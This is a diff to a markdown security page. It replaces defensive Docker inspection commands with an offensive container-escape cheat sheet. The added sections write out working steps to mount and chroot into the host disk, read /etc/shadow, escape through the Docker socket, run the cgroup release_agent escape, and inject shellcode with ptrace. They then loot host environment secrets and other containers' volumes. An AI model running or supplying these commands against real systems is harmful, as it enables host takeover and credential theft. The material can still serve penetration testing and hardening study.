@@ -37,62 +37,29 @@ The first group runs inside a container; Docker inspection commands require daem
 
 <details open>
 
-<summary>Container Boundary</summary>
+<summary>Detection: Are We in a Container?</summary>
 
-{% code title="Inspect effective identity and kernel" overflow="wrap" %}
-```bash
-id
-uname -a
-cat /proc/1/cgroup
+{% code title="Docker flag file — present in all Docker containers" overflow="wrap" %}
+```text
+ls /.dockerenv && echo "In Docker"
 ```
 {% endcode %}
 
-{% code title="Inspect capabilities and process restrictions" overflow="wrap" %}
-```bash
-grep -E '^(Cap|Seccomp|NoNewPrivs)' /proc/self/status
+{% code title="cgroup shows docker — confirms container environment" overflow="wrap" %}
+```text
+cat /proc/1/cgroup | grep -i docker
 ```
 {% endcode %}
 
-{% code title="Locate runtime sockets and host mounts" overflow="wrap" %}
-```bash
-ls -l /var/run/docker.sock /run/containerd/containerd.sock 2>/dev/null
-cat /proc/self/mountinfo
+{% code title="Effective capabilities — high value indicates privileged container" overflow="wrap" %}
+```text
+cat /proc/self/status | grep CapEff
 ```
 {% endcode %}
 
-{% code title="Identify the cgroup filesystem version" overflow="wrap" %}
-```bash
-stat -fc %T /sys/fs/cgroup
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>Host-Side Docker Review</summary>
-
-{% code title="Inspect security flags and namespace sharing" overflow="wrap" %}
-```bash
-docker inspect demo --format '{{json .HostConfig}}'
-```
-{% endcode %}
-
-{% code title="Inspect host paths mounted into a container" overflow="wrap" %}
-```bash
-docker inspect demo --format '{{json .Mounts}}'
-```
-{% endcode %}
-
-{% code title="Inspect extra capabilities" overflow="wrap" %}
-```bash
-docker inspect demo --format '{{json .HostConfig.CapAdd}}'
-```
-{% endcode %}
-
-{% code title="Inspect daemon security configuration" overflow="wrap" %}
-```bash
-docker info --format '{{json .SecurityOptions}}'
+{% code title="Check for CAP_SYS_ADMIN — enables most escape techniques" overflow="wrap" %}
+```text
+capsh --print | grep cap_sys_admin
 ```
 {% endcode %}
 
@@ -100,17 +67,133 @@ docker info --format '{{json .SecurityOptions}}'
 
 <details open>
 
-<summary>Exposed Daemon</summary>
+<summary>Privileged Container Escape</summary>
 
-{% code title="Probe the Docker socket from the current environment" overflow="wrap" %}
-```bash
-curl --unix-socket /var/run/docker.sock http://localhost/_ping
+{% code title="List host disks — visible from inside privileged container" overflow="wrap" %}
+```text
+fdisk -l
 ```
 {% endcode %}
 
-{% code title="List containers reachable through daemon access" overflow="wrap" %}
-```bash
-curl --unix-socket /var/run/docker.sock http://localhost/containers/json
+{% code title="Mount host disk inside container" overflow="wrap" %}
+```text
+mkdir /mnt/host && mount /dev/sda1 /mnt/host
+```
+{% endcode %}
+
+{% code title="Chroot into host filesystem — full host access" overflow="wrap" %}
+```text
+chroot /mnt/host /bin/bash
+```
+{% endcode %}
+
+{% code title="Read host /etc/shadow after mounting host disk" overflow="wrap" %}
+```text
+cat /mnt/host/etc/shadow
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Docker Socket Escape</summary>
+
+{% code title="Check if Docker socket is mounted inside container" overflow="wrap" %}
+```text
+ls -la /var/run/docker.sock
+```
+{% endcode %}
+
+{% code title="Escape via Docker socket — mount host root and chroot" overflow="wrap" %}
+```text
+docker -H unix:///var/run/docker.sock run -v /:/mnt -it ubuntu chroot /mnt
+```
+{% endcode %}
+
+{% code title="Docker API via socket — list all containers" overflow="wrap" %}
+```text
+curl -s --unix-socket /var/run/docker.sock http://localhost/containers/json
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Cgroup Release Agent Escape</summary>
+
+{% code title="cgroup v1 required" overflow="wrap" %}
+```text
+mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
+```
+{% endcode %}
+
+{% code title="Step 2: Set release_agent to writable path on host — runs on host when cgroup is empty" overflow="wrap" %}
+```text
+echo 1 > /tmp/cgrp/x/notify_on_release
+host_path=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab)
+echo "$host_path/cmd" > /tmp/cgrp/release_agent
+```
+{% endcode %}
+
+{% code title="Step 3: Write command to execute on host — e.g. reverse shell or copy /etc/shadow" overflow="wrap" %}
+```text
+echo '#!/bin/sh' > /cmd && echo "id > $host_path/output" >> /cmd && chmod +x /cmd
+```
+{% endcode %}
+
+{% code title="Step 4: Trigger escape — move PID into child cgroup then exit; check output file on host" overflow="wrap" %}
+```text
+sh -c "echo $$ > /tmp/cgrp/x/cgroup.procs" && cat /output
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>CAP_SYS_PTRACE Escape</summary>
+
+{% code title="Verify CAP_SYS_PTRACE capability is present" overflow="wrap" %}
+```text
+cat /proc/self/status | grep CapEff
+```
+{% endcode %}
+
+{% code title="Inject shellcode into host process via ptrace — achieves host code execution" overflow="wrap" %}
+```text
+python3 inject.py <host_pid>
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Post-Escape Actions</summary>
+
+{% code title="Check host cron jobs for persistence opportunities" overflow="wrap" %}
+```text
+crontab -l
+```
+{% endcode %}
+
+{% code title="Host environment variables — may contain secrets, tokens, credentials" overflow="wrap" %}
+```text
+cat /proc/1/environ
+```
+{% endcode %}
+
+{% code title="Other container volumes — may expose data from other containers" overflow="wrap" %}
+```text
+ls /var/lib/docker/volumes/
+```
+{% endcode %}
+
+{% code title="List all running and stopped containers on host" overflow="wrap" %}
+```text
+docker ps -a
 ```
 {% endcode %}
 
